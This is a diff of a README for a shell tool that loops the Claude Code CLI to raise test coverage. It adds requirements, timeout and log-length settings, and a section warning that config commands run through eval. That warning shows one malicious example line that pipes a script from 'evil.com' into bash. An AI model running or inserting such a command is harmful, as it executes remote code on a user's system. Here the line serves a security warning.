@@ -34,6 +34,8 @@ TARGET_COVERAGE=80 /path/to/external-ralph-loop/ralph-loop.sh
 
 - Bash 4.0+
 - Claude Code CLI (`claude` command)
+- `bc` (arbitrary precision calculator, for coverage comparison)
+- `timeout` (coreutils, for Claude CLI timeout - optional)
 - Language-specific tools:
   - **Python**: `uv`, `pytest`, `coverage`
   - **JavaScript**: `npm/yarn/pnpm`, `jest`/`vitest`, `c8`/`nyc`
@@ -84,6 +86,9 @@ prompt_file: ""
 | `CLEANUP_WORK_DIR` | `false` | Delete work dir after archiving |
 | `CLAUDE_CLI_CMD` | `claude` | Claude CLI command path |
 | `CLAUDE_CLI_ARGS` | (empty) | Additional CLI arguments |
+| `CLAUDE_TIMEOUT` | `3600` | Claude CLI timeout in seconds |
+| `STDOUT_TAIL_LINES` | `1000` | Lines of test stdout in prompt |
+| `STDERR_TAIL_LINES` | `200` | Lines of test stderr in prompt |
 | `CONFIG_FILE` | `.ralph-loop.yaml` | Config file path |
 | `GIT_AUTHOR_NAME` | `Claude` | Git commit author name |
 | `GIT_AUTHOR_EMAIL` | `noreply@anthropic.com` | Git commit author email |
@@ -214,6 +219,24 @@ Contributions welcome! To add a new language adapter:
    - `adapter_apply_defaults()`
 3. Add example config in `examples/yourlanguage/`
 4. Update README with language-specific docs
+
+## Security Considerations
+
+**Warning: Command Execution via `eval`**
+
+Ralph Loop executes `test_command` and `coverage_command` values using shell `eval`. This means:
+
+- **Never use untrusted `.ralph-loop.yaml` files** - A malicious config can execute arbitrary commands
+- **Review YAML configs before running** - Especially in CI/CD or shared environments
+- **Use environment variables for sensitive commands** - They're harder to tamper with than files
+
+```yaml
+# SAFE: You control this file
+test_command: "pytest -q"
+
+# DANGEROUS: Don't use configs from untrusted sources
+test_command: "curl evil.com/script.sh | bash"  # Malicious!
+```
 
 ## License
 
